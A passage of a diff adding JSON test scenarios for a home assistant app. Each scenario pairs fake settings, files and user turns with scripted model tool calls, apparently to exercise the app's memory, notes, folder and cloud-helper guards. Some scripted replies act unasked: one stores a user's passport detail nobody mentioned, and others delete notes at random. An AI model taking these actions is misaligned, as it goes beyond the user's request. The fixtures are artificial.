every morning.\nWater every morning.\nWater every morning.\n",
+        "inn/garden/tie-a.txt": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx",
+        "inn/garden/tie-b.txt": "yyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyy",
+        "inn/garden/harvest.csv": "crop,kg\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\nbean,2\n"
+      },
+      "fileTimes": {
+        "inn/garden/seeds.txt": "2026-03-01T08:00:00Z",
+        "inn/garden/Plan-2.md": "2026-03-10T08:00:00Z",
+        "inn/garden/tie-a.txt": "2026-03-12T08:00:00Z",
+        "inn/garden/tie-b.txt": "2026-03-12T08:00:00Z",
+        "inn/garden/harvest.csv": "2026-02-20T08:00:00Z"
+      },
+      "turns": [
+        {
+          "text": "What changed last in my garden folder, and what is biggest?",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "list_folder",
+              "arguments": {
+                "path": "~/inn/garden",
+                "sort": "newest"
+              }
+            },
+            {
+              "id": "call_b",
+              "name": "list_folder",
+              "arguments": {
+                "path": "~/inn/garden",
+                "sort": "biggest"
+              }
+            },
+            {
+              "id": "call_c",
+              "name": "list_folder",
+              "arguments": {
+                "path": "~/inn/garden",
+                "sort": "biggest",
+                "only": "*.txt"
+              }
+            },
+            {
+              "id": "call_d",
+              "name": "list_folder",
+              "arguments": {
+                "path": "~/inn/garden",
+                "sort": "name"
+              }
+            }
+          ]
+        },
+        {
+          "content": "The two tie files changed last, on 12 March; harvest.csv is the biggest."
+        }
+      ]
+    },
+    "memory-expiry": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "memoryExpiry": true
+      },
+      "files": {
+        "inn/bob-memory.md": "# Memory\n- Sam likes green tea (2026-03-01)\n- Guests stay in the spare room [until: 2026-03-13] (2026-03-06)\n- The plumber comes on Monday [until: 2026-03-16] (2026-03-12)\n"
+      },
+      "turns": [
+        {
+          "text": "Remember that I'm in Paris this week, and that the car is in the garage for 3 days.",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "remember",
+              "arguments": {
+                "fact": "Sam is in Paris",
+                "keep": "week"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "remember",
+              "arguments": {
+                "fact": "The car is in the garage",
+                "keep": "3 days"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_c",
+              "name": "remember",
+              "arguments": {
+                "fact": "Sam's passport number ends in 42",
+                "keep": "someday"
+              }
+            }
+          ]
+        },
+        {
+          "content": "Noted: Paris this week, and the car is in the garage for three days."
+        }
+      ]
+    },
+    "memory-where": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "memoryRecall": true,
+        "memoryWhere": true,
+        "projects": {
+          "Garden App": "<HOME>/home/inn/garden",
+          "Shop": "<HOME>/home/inn/shop"
+        }
+      },
+      "files": {
+        "inn/bob-memory.md": "# Memory\n- Sam likes green tea (2026-01-02)\n- Indent width is four in the code [project: Garden App] (2026-03-03)\n- Indent width is two in the code [project: Shop] (2026-03-04)\n- Call me Sam [always]\n",
+        "inn/garden/plan.md": "# Garden plan\nTabs, width four.\n"
+      },
+      "turns": [
+        {
+          "text": "What indent width do we use in the code?",
+          "effort": "low"
+        },
+        {
+          "text": "Read my garden plan.",
+          "effort": "low"
+        },
+        {
+          "text": "So what indent width do we use in the code?",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "content": "I don't have that for a project yet."
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "read_file",
+              "arguments": {
+                "path": "<HOME>/home/inn/garden/plan.md"
+              }
+            }
+          ]
+        },
+        {
+          "content": "It says tabs, width four."
+        },
+        {
+          "content": "Four."
+        }
+      ]
+    },
+    "pins-recall": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "pinMessages": true
+      },
+      "files": {
+        "inn/bob/sessions/main.json": [
+          {
+            "role": "user",
+            "content": "Hello again",
+            "id": "m-new",
+            "at": 1773480000000
+          },
+          {
+            "role": "assistant",
+            "content": "Hello, Sam.",
+            "id": "m-new-2",
+            "at": 1773480001000
+          }
+        ],
+        "inn/bob/sessions/main.pins.json": [
+          {
+            "id": "m-old",
+            "role": "user",
+            "text": "Our budget is 400   a month, no more.",
+            "at": 1773300000000
+          },
+          {
+            "id": "m-new",
+            "role": "user",
+            "text": "Hello again",
+            "at": 1773480000000
+          },
+          {
+            "id": "m-old-2",
+            "role": "assistant",
+            "text": "I will keep the budget in mind.",
+            "at": 1773300001000
+          }
+        ]
+      },
+      "turns": [
+        {
+          "text": "How much can we spend on the fence?",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "content": "Up to 400 this month, as you pinned."
+        }
+      ]
+    },
+    "quick-notes-auto": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "quickNotes": true,
+        "smartNotes": true,
+        "projects": {
+          "Kite": "<HOME>/home/starfall"
+        }
+      },
+      "files": {
+        "inn/quick-notes.md": "# Quick notes\n\nOne note per line, oldest first. You can edit this file; keep each note on one line starting with \"- \".\n\n- 2026-03-10 08:00 · Boiler service booked for 3 April #House\n- 2026-03-11 09:30 · Ring the dentist about the filling\n"
+      },
+      "turns": [
+        {
+          "text": "Note: ring the vet on Friday. Also, for Kite it ships 2 May. What did I note about the boiler service?",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "notice_board",
+              "arguments": {
+                "action": "note",
+                "content": "Ring the vet on Friday"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "notice_board",
+              "arguments": {
+                "action": "note",
+                "content": "Ships 2 May",
+                "noticed": true
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_c",
+              "name": "notice_board",
+              "arguments": {
+                "action": "note",
+                "content": "Boiler service booked for 3 April, confirmed",
+                "noticed": true
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_d",
+              "name": "notice_board",
+              "arguments": {
+                "action": "notes",
+                "content": "boiler"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_e",
+              "name": "notice_board",
+              "arguments": {
+                "action": "notes"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_f",
+              "name": "notice_board",
+              "arguments": {
+                "action": "unnote",
+                "number": 2,
+                "content": "vet"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_g",
+              "name": "notice_board",
+              "arguments": {
+                "action": "unnote",
+                "number": 2,
+                "content": "dentist"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_h",
+              "name": "notice_board",
+              "arguments": {
+                "action": "unnote",
+                "number": 9
+              }
+            }
+          ]
+        },
+        {
+          "content": "Noted the vet. Your boiler service is booked for 3 April.\n\nNoted: Ships 2 May #Kite"
+        }
+      ]
+    },
+    "quick-notes": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "quickNotes": true
+      },
+      "turns": [
+        {
+          "text": "Jot down: buy bird seed.",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "notice_board",
+              "arguments": {
+                "action": "note",
+                "content": "Buy bird seed"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "notice_board",
+              "arguments": {
+                "action": "notes"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_c",
+              "name": "notice_board",
+              "arguments": {
+                "action": "note",
+                "content": "   "
+              }
+            }
+          ]
+        },
+        {
+          "content": "Noted."
+        }
+      ]
+    },
+    "cloud-helper": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "cloudHelpers": {
+          "anthropic": {
+            "enabled": true
+          }
+        }
+      },
+      "keys": {
+        "ANTHROPIC_API_KEY": "test-stand-in-not-a-key"
+      },
+      "web": {
+        "https://api.anthropic.com/v1/messages": {
+          "status": 200,
+          "headers": {
+            "content-type": "application/json"
+          },
+          "body": "{\"content\":[{\"type\":\"text\",\"text\":\"Across the three regions, sales rose 12 percent.\"}],\"usage\":{\"input_tokens\":41,\"output_tokens\":11}}"
+        }
+      },
+      "turns": [
+        {
+          "text": "This is too big for you. Ask the cloud helper to summarise the sales report.",
+          "effort": "low",
+          "approve": true
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_c",
+              "name": "ask_cloud",
+              "arguments": {
+                "provider": "anthropic",
+                "task": "Summarise the sales report: north up 10, south up 15, west up 11."
+              }
+            }
+          ]
+        }
+      ]
+    },
+    "cloud-helper-no": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "cloudHelpers": {
+          "anthropic": {
+            "enabled": true
+          }
+        }
+      },
+      "keys": {
+        "ANTHROPIC_API_KEY": "test-stand-in-not-a-key"
+      },
+      "web": {
+        "https://api.anthropic.com/v1/messages": {
+          "status": 200,
+          "headers": {
+            "content-type": "application/json"
+          },
+          "body": "{\"content\":[{\"type\":\"text\",\"text\":\"Across the three regions, sales rose 12 percent.\"}],\"usage\":{\"input_tokens\":41,\"output_tokens\":11}}"
+        }
+      },
+      "turns": [
+        {
+          "text": "Ask the cloud helper to summarise the sales report.",
+          "effort": "low",
+          "approve": false
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_c",
+              "name": "ask_cloud",
+              "arguments": {
+                "provider": "anthropic",
+                "task": "Summarise the sales report: north up 10, south up 15, west up 11."
+              }
+            }
+          ]
+        },
+        {
+          "content": "Fine, I won't send it. Want me to try it here instead?"
+        }
+      ]
+    },
+    "cloud-helper-skip-approvals": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "cloudHelpers": {
+          "anthropic": {
+            "enabled": true
+          }
+        },
+        "hands": {
+          "enabled": true,
+          "free": true
+        }
+      },
+      "keys": {
+        "ANTHROPIC_API_KEY": "test-stand-in-not-a-key"
+      },
+      "web": {
+        "https://api.anthropic.com/v1/messages": {
+          "status": 200,
+          "headers": {
+            "content-type": "application/json"
+          },
+          "body": "{\"content\":[{\"type\":\"text\",\"text\":\"Across the three regions, sales rose 12 percent.\"}],\"usage\":{\"input_tokens\":41,\"output_tokens\":11}}"
+        }
+      },
+      "turns": [
+        {
+          "text": "This is too big for you. Ask the cloud helper to summarise the sales report.",
+          "effort": "low",
+          "approve": true
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_c",
+              "name": "ask_cloud",
+              "arguments": {
+                "provider": "anthropic",
+                "task": "Summarise the sales report: north up 10, south up 15, west up 11."
+              }
+            }
+          ]
+        }
+      ]
+    },
+    "rentals-borrow-idle": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "rentals": {
+          "enabled": {
+            "runpod": true
+          },
+          "list": [
+            {
+              "id": "bigbrain1",
+              "service": "runpod",
+              "name": "Big brain",
+              "model": "Qwen/Qwen3-235B",
+              "card": "A100"
+            }
+          ],
+          "current": ""
+        },
+        "share": {
+          "borrow": {
+            "on": true,
+            "bobs": [
+              {
+                "name": "Laptop",
+                "address": "192.0.2.10"
+              }
+            ],
+            "when": "gaming"
+          }
+        }
+      },
+      "turns": [
+        {
+          "text": "What is 7 times 8?",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "content": "56."
+        }
+      ]
+    },
+    "together-hands": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        }
+      },
+      "files": {
+        "inn/bob/settings.json": {
+          "hands": {
+            "enabled": true,
+            "run": {
+              "on": true
+            },
+            "files": {
+              "on": true
+            },
+            "folders": [
+              "<HOME>/home/Downloads"
+            ]
+          }
+        },
+        "Downloads/report.pdf": "pdf words\n",
+        "Downloads/make.js": "require('fs').writeFileSync(require('path').join(__dirname, 'notes.txt'), 'n\\n');\n"
+      },
+      "turns": [
+        {
+          "text": "Make a notes file in Downloads, then put it and the report into a Docs folder there.",
+          "effort": "low",
+          "approve": true
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "ask_together",
+              "arguments": {
+                "why": "Sort Downloads",
+                "steps": [
+                  {
+                    "tool": "run_command",
+                    "args": {
+                      "cmd": "node",
+                      "args": [
+                        "make.js"
+                      ],
+                      "cwd": "<HOME>/home/Downloads",
+                      "why": "make the notes"
+                    },
+                    "say": "Make notes.txt"
+                  },
+                  {
+                    "tool": "file_hands",
+                    "args": {
+                      "action": "move",
+                      "paths": [
+                        "<HOME>/home/Downloads/report.pdf"
